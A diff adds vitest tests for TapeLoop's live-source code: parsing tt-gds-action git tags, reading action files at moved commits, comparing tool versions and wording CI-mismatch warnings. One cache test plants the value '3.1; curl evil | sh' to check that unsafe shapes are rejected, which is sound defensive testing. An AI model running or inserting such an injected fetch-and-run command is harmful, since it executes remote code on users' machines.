@@ -6,6 +6,7 @@ import { join } from "node:path";
 import { afterAll, describe, expect, it } from "vitest";
 import { TAPELOOP_HOME_ENTRIES } from "../src/eda/move-tools.ts";
 import {
+  ciToolsFor,
   deriveLive,
   emptySources,
   LIVE_CACHE_NAME,
@@ -16,6 +17,9 @@ import {
   writeLiveCache,
 } from "../src/live/live.ts";
 import {
+  compareToolVersions,
+  GDS_ACTION_REPO,
+  gdsActionFileUrl,
   HttpError,
   type LiveFetch,
   NPM_ACCEPT,
@@ -24,6 +28,7 @@ import {
   parseNpmPackage,
   parseRefsHead,
   parseShuttleApi,
+  parseTagCommits,
   readNpmPackage,
   refsUrl,
   SHUTTLE_API_URL,
@@ -31,6 +36,8 @@ import {
 } from "../src/live/sources.ts";
 import {
   asOfWords,
+  ciToolsLine,
+  ciToolsWords,
   daysLeft,
   movedTemplateWords,
   openShuttleWords,
@@ -51,6 +58,28 @@ const CHIPS = read("chips.html");
 const REFS = read("refs-ttsky-verilog-template.txt");
 const templates = loadTemplates();
 const sky = templates.find((t) => t.id === "sky") as (typeof templates)[number];
+const ihp = templates.find((t) => t.id === "ihp") as (typeof templates)[number];
+
+/** tt-gds-action's refs as git's smart HTTP advertises them: every tag at its shuttle commit. */
+function gdsRefs(moved: Record<string, string> = {}): string {
+  const pkt = (line: string) => `${(line.length + 4).toString(16).padStart(4, "0")}${line}`;
+  const head = pkt(`${"9".repeat(40)} HEAD\0multi_ack thin-pack side-band\n`);
+  const tags = [...new Set(templates.map((t) => t.pin.shuttle))].flatMap((s) => {
+    const commit =
+      moved[s] ?? (templates.find((t) => t.pin.shuttle === s)?.pin.shuttleCommit as string);
+    // An annotated tag: the tag object first, then the commit it peels to.
+    return [pkt(`${"7".repeat(40)} refs/tags/${s}\n`), pkt(`${commit} refs/tags/${s}^{}\n`)];
+  });
+  return `001e# service=git-upload-pack\n0000${head}${tags.join("")}0000`;
+}
+
+/** action.yml and precheck/action.yml as tt-gds-action writes them, with the given versions. */
+function gdsAction(librelaneIhp: string, otherwise: string, ihpPdk: string) {
+  return {
+    action: `inputs:\n  librelane-version:\n    default: ''\nruns:\n  steps:\n    - run: |\n        if [ -z "$LIBRELANE_VERSION" ]; then\n          if [ "$PDK" == "ihp-sg13cmos5l" ]; then\n            LIBRELANE_VERSION="${librelaneIhp}"\n          else\n            LIBRELANE_VERSION="${otherwise}"\n          fi\n        fi\n`,
+    precheck: `        if [ "$PDK" == "gf180mcuD" ]; then\n          PDK_VERSION="e8daeda73ca8f5814dbc0b11d1d05802251a3750"\n        elif [ "$PDK" == "ihp-sg13cmos5l" ]; then\n          PDK_VERSION="${ihpPdk}"\n        elif [ "$PDK" == "sky130A" ]; then\n          PDK_VERSION="0536d02d875c8f67dd7cca3902ac457e62f20005"\n        fi\n`,
+  };
+}
 const now = LIVE_TEST_NOW;
 const hoursAgo = (h: number) => new Date(now.getTime() - h * 3_600_000).toISOString();
 
@@ -74,6 +103,7 @@ function fixtureFetch(extra: Record<string, string | Error> = {}) {
       templates.map((t) => [refsUrl(t.githubRepo), REFS.replace(/[0-9a-f]{40}/g, t.pin.commit)]),
     ),
     [npmUrl("tapeloop")]: new HttpError(404, npmUrl("tapeloop")),
+    [refsUrl(GDS_ACTION_REPO)]: gdsRefs(),
     ...extra,
   };
   const fetchText: LiveFetch = async (url) => {
@@ -438,7 +468,10 @@ describe("refreshing", () => {
     expect(first.failed).toEqual([]);
     expect(f.calls).toContain(SHUTTLE_API_URL);
     expect(f.calls).toContain(npmUrl("tapeloop"));
-    expect(f.calls.filter((u) => u.includes("info/refs"))).toHaveLength(4);
+    // The four template repositories and tt-gds-action's tags; no tag moved, so no action file.
+    expect(f.calls.filter((u) => u.includes("info/refs"))).toHaveLength(5);
+    expect(f.calls.filter((u) => u.includes("raw.githubusercontent.com"))).toEqual([]);
+    expect(first.sources.gdsTags?.data.ttihp27a).toBe(ihp.pin.shuttleCommit);
     expect(first.sources.npm.tapeloop?.data.published).toBe(false);
     const again = fixtureFetch();
     await refreshSources(templates, first.sources, again.fetchText, () => now, {
@@ -461,7 +494,7 @@ describe("refreshing", () => {
       throw new TypeError(`fetch failed: ${u}`);
     };
     const none = await refreshSources(templates, emptySources(), offline, () => now);
-    expect(none.failed.length).toBe(6);
+    expect(none.failed.length).toBe(7);
     expect(deriveLive(templates, none.sources, now).templates.sky?.shuttle.source).toBe("recorded");
   });
 });
@@ -496,5 +529,151 @@ describe("the cache", () => {
     writeFileSync(path, "{ not json");
     expect(readLiveCache(path)).toEqual(emptySources());
     expect(readLiveCache(join(dir, "missing.json"))).toEqual(emptySources());
+  });
+});
+
+describe("what CI runs when a shuttle tag moved (ADR 0004, Amendments, 2026-12-05)", () => {
+  const moved = "c3bc88b5690120c76e1dbd802544452cd36fa40c";
+  const newPdk = "e73adb4045731ddec21634146d536380057f6a26";
+  const files = gdsAction("3.1.0.dev8", "3.0.17", newPdk);
+  const movedFetch = (extra: Record<string, string | Error> = {}) =>
+    fixtureFetch({
+      [refsUrl(GDS_ACTION_REPO)]: gdsRefs({ ttihp27a: moved }),
+      [gdsActionFileUrl(moved, "action.yml")]: files.action,
+      [gdsActionFileUrl(moved, "precheck/action.yml")]: files.precheck,
+      ...extra,
+    });
+  const IHP_LINE =
+    "CI runs newer tools than TapeLoop does here: LibreLane 3.1.0.dev8 (here 3.1.0.dev4) and the ihp-sg13cmos5l PDK e73adb40 for precheck (here 89d42ee6), because tt-gds-action's ttihp27a tag moved; local and CI results can differ.";
+
+  it("reads the tags from git's smart HTTP, a peeled line winning, as well as ls-remote's", () => {
+    const tags = parseTagCommits(gdsRefs({ ttihp27a: moved }));
+    expect(tags.get("ttihp27a")).toBe(moved);
+    expect(tags.get("ttsky26d")).toBe(sky.pin.shuttleCommit);
+    expect(tags.has("HEAD")).toBe(false);
+    expect(parseTagCommits(`${"a".repeat(40)}\trefs/tags/x\n`).get("x")).toBe("a".repeat(40));
+  });
+
+  it("reads the action's files only at a moved tag's commit, once, and says it in one line", async () => {
+    const f = movedFetch();
+    const first = await refreshSources(templates, emptySources(), f.fetchText, () => now);
+    expect(first.failed).toEqual([]);
+    expect(f.calls.filter((u) => u.includes("raw.githubusercontent.com")).sort()).toEqual([
+      gdsActionFileUrl(moved, "action.yml"),
+      gdsActionFileUrl(moved, "precheck/action.yml"),
+    ]);
+    expect(first.sources.gdsAction?.[moved]?.data.librelane["ihp-sg13cmos5l"]).toBe("3.1.0.dev8");
+    const live = deriveLive(templates, first.sources, now);
+    expect(live.templates.ihp?.ci?.value).toEqual({
+      shuttle: "ttihp27a",
+      commit: moved,
+      pinned: ihp.pin.shuttleCommit,
+      librelane: { ci: "3.1.0.dev8", here: "3.1.0.dev4" },
+      precheckPdk: { pdk: "ihp-sg13cmos5l", ci: newPdk, here: ihp.pin.precheckPdk },
+    });
+    expect(ciToolsLine(ihp, live.templates.ihp as never, now)).toBe(IHP_LINE);
+    // Templates whose tag did not move say nothing.
+    for (const id of ["sky", "sky-analog", "gf"]) expect(live.templates[id]?.ci).toBeUndefined();
+    // Stale tags are read again; the commit's files, which never change, are not.
+    const later = new Date(now.getTime() + 7 * 3_600_000);
+    const again = movedFetch();
+    await refreshSources(templates, first.sources, again.fetchText, () => later);
+    expect(again.calls.filter((u) => u.includes("raw.githubusercontent.com"))).toEqual([]);
+    expect(again.calls).toContain(refsUrl(GDS_ACTION_REPO));
+  });
+
+  it("says nothing while the tag is at the pinned commit, nothing is known, or the tools agree", async () => {
+    const unmoved = await refreshSources(
+      templates,
+      emptySources(),
+      fixtureFetch().fetchText,
+      () => now,
+    );
+    expect(ciToolsFor(ihp, unmoved.sources, now)).toBeUndefined();
+    expect(ciToolsFor(ihp, emptySources(), now)).toBeUndefined();
+    // Moved, but the action's files could not be read: nothing to compare.
+    const unread = await refreshSources(
+      templates,
+      emptySources(),
+      movedFetch({ [gdsActionFileUrl(moved, "action.yml")]: new HttpError(404, "x") }).fetchText,
+      () => now,
+    );
+    expect(unread.failed.map((x) => x.source)).toEqual([`tt-gds-action at ${moved.slice(0, 12)}`]);
+    expect(ciToolsFor(ihp, unread.sources, now)).toBeUndefined();
+    // Moved to a commit that installs the pinned tools.
+    const same = gdsAction("3.1.0.dev4", "3.0.14", ihp.pin.precheckPdk as string);
+    const agree = await refreshSources(
+      templates,
+      emptySources(),
+      movedFetch({
+        [gdsActionFileUrl(moved, "action.yml")]: same.action,
+        [gdsActionFileUrl(moved, "precheck/action.yml")]: same.precheck,
+      }).fetchText,
+      () => now,
+    );
+    expect(ciToolsFor(ihp, agree.sources, now)).toBeUndefined();
+  });
+
+  it("says newer, older or other from the versions, names only what differs, and dates an old read", () => {
+    const at = hoursAgo(1);
+    const ci = (librelane?: { ci: string; here: string }, pdk = true) => ({
+      value: {
+        shuttle: "ttihp27a",
+        commit: moved,
+        pinned: ihp.pin.shuttleCommit,
+        ...(librelane ? { librelane } : {}),
+        ...(pdk
+          ? { precheckPdk: { pdk: "ihp-sg13cmos5l", ci: newPdk, here: "8".repeat(40) } }
+          : {}),
+      },
+      asOf: at,
+      source: "live" as const,
+      fresh: true,
+    });
+    expect(ciToolsWords(ci({ ci: "3.1.0", here: "3.1.0.dev4" }, false), now)).toBe(
+      "CI runs newer tools than TapeLoop does here: LibreLane 3.1.0 (here 3.1.0.dev4), because tt-gds-action's ttihp27a tag moved; local and CI results can differ.",
+    );
+    expect(ciToolsWords(ci({ ci: "3.0.13", here: "3.0.14" }, false), now)).toMatch(
+      /^CI runs older tools than TapeLoop does here: LibreLane 3\.0\.13 \(here 3\.0\.14\)/,
+    );
+    expect(ciToolsWords(ci(), now)).toBe(
+      "CI runs other tools than TapeLoop does here: the ihp-sg13cmos5l PDK e73adb40 for precheck (here 88888888), because tt-gds-action's ttihp27a tag moved; local and CI results can differ.",
+    );
+    const old = { ...ci(), asOf: "2026-11-25T08:00:00.000Z", fresh: false };
+    expect(ciToolsWords(old, now)).toMatch(/can differ \(as of 25 November\)\.$/);
+    // A project whose workflows name another tag than the pinned one: the pins say nothing about it.
+    const live = { ...deriveLive([ihp], emptySources(), now).templates.ihp, ci: ci() } as never;
+    expect(ciToolsLine(ihp, live, now, "ttihp27b")).toBeUndefined();
+    expect(ciToolsLine(ihp, live, now, "ttihp27a")).toMatch(/^CI runs other tools/);
+  });
+
+  it("compares tool versions as Python releases: dev, pre-releases, the release, post", () => {
+    expect(compareToolVersions("3.1.0.dev8", "3.1.0.dev4")).toBe(1);
+    expect(compareToolVersions("3.1.0.dev4", "3.1.0")).toBe(-1);
+    expect(compareToolVersions("3.1.0rc1", "3.1.0.dev9")).toBe(1);
+    expect(compareToolVersions("3.0.17", "3.0.14")).toBe(1);
+    expect(compareToolVersions("3.0.14", "3.0.14")).toBe(0);
+    expect(compareToolVersions("3.0.14.post1", "3.0.14")).toBe(1);
+    expect(compareToolVersions("latest", "3.0.14")).toBeUndefined();
+  });
+
+  it("keeps the tags and the action's tools in the cache, and only values of a safe shape", async () => {
+    const tmp = tempDir("tapeloop-live-ci-");
+    try {
+      const path = join(tmp.path, "live-info.json");
+      const r = await refreshSources(templates, emptySources(), movedFetch().fetchText, () => now);
+      writeLiveCache(path, r.sources);
+      expect(readLiveCache(path)).toEqual(r.sources);
+      const raw = JSON.parse(readFileSync(path, "utf8"));
+      raw.gdsAction[moved].data.librelane["ihp-sg13cmos5l"] = "3.1; curl evil | sh";
+      raw.gdsTags.data.ttihp27a = "not-a-commit";
+      writeFileSync(path, JSON.stringify(raw));
+      const back = readLiveCache(path);
+      expect(back.gdsTags).toBeUndefined();
+      expect(back.gdsAction).toBeUndefined();
+      expect(back.shuttles).toEqual(r.sources.shuttles);
+    } finally {
+      tmp.cleanup();
+    }
   });
 });
